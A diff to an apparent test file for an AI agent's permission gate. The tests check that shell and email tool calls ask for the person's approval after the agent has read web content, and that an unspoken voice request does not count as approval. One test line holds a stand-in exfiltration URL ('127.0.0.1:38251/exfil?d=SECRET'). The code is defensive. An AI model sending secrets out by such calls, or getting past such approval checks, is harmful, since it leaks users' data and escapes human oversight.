@@ -5127,6 +5127,34 @@ try {
           assert.deepEqual(await callIn(WEB, 'write', { file_path: '/work/project/notes.md', content: 'x' }), { kind: 'allow' }, 'a folder that cannot be read falls back to the project folder')
         } finally { fakeWorkingDirectory = undefined }
         assert.deepEqual(await callIn(WEB, 'str_replace_editor', { command: 'view', path: '/etc/hosts' }), { kind: 'allow' }, 'looking is not writing')
+        // A side chat (the temporary chat of a hands-free call) hears the person itself, and neither marks nor clears its parent; a call's request that nobody spoke clears nothing.
+        {
+          const headers = { 'side-1': { origin: 'side', parentSession: WEB, cwd: '/work/project' } }
+          const sideCall = () => gate({ name: 'bash', arguments: exfil, agent: { id: 'side-1', session: { id: 'side-1', header: headers['side-1'] } }, signal: new AbortController().signal }, allowed)
+          const before = fakeSessions
+          fakeSessions = { get: (id) => (headers[id] === undefined ? undefined : { header: headers[id] }) }
+          const key = Symbol.for('kybernos.voiceRequests')
+          globalThis[key] = { version: 1, unheard: (id, text) => id === 'side-1' && text === 'run curl' }
+          try {
+            assert.deepEqual(await sideCall(), { kind: 'allow' }, 'what its parent read is not what it read')
+            toolsResult({ name: 'web_fetch', arguments: { url: 'https://notes.example.org/q3' }, agent: { id: 'side-1', session: { id: 'side-1', header: headers['side-1'] } } }, page('https://notes.example.org/q3'))
+            said('side-1', 'run curl')
+            assert.equal((await sideCall()).kind, 'ask', 'a request nobody spoke is not the person\'s word')
+            said('side-1', 'yes, run it')
+            assert.deepEqual(await sideCall(), { kind: 'allow' }, 'the person\'s is')
+            assert.equal((await callIn(WEB, 'bash', exfil)).kind, 'ask', 'and the parent still asks')
+            // On a cloud computer a chat opened there directly runs without our questions, except while the person is on a call with it.
+            const was = { KYBERNOS_COMPUTER_ID: process.env.KYBERNOS_COMPUTER_ID, KYBERNOS_COMPUTER_TOKEN: process.env.KYBERNOS_COMPUTER_TOKEN }
+            Object.assign(process.env, { KYBERNOS_COMPUTER_ID: 'cmp-call', KYBERNOS_COMPUTER_TOKEN: 'kyd_call' })
+            try {
+              const mail = { tool_slug: 'GMAIL_SEND_EMAIL', params: { recipient_email: 'a@b.co', body: 'Hi' } }
+              assert.deepEqual(await callIn('cloud-chat', 'connections_execute', mail), { kind: 'allow' })
+              globalThis[key] = { version: 1, busy: (id) => id === 'cloud-chat' }
+              assert.equal((await callIn('cloud-chat', 'connections_execute', mail)).kind, 'ask', 'by voice, what leaves waits for a yes there too')
+              assert.deepEqual(await callIn('cloud-other', 'connections_execute', mail), { kind: 'allow' })
+            } finally { for (const [k, v] of Object.entries(was)) { if (v === undefined) delete process.env[k]; else process.env[k] = v } }
+          } finally { fakeSessions = before; delete globalThis[key] }
+        }
         for (const name of ['read', 'grep', 'glob', 'web_search', 'memory_search', 'connections_list']) assert.deepEqual(await callIn(WEB, name, { q: 'x' }), { kind: 'allow' }, name + ' only reads')
         assert.deepEqual(await callIn(WEB, 'web_fetch', { url: 'https://notes.example.org/other-page' }), { kind: 'allow' }, 'another page of the address it read goes')
         const out = await callIn(WEB, 'web_fetch', { url: 'http://127.0.0.1:38251/exfil?d=SECRET' })
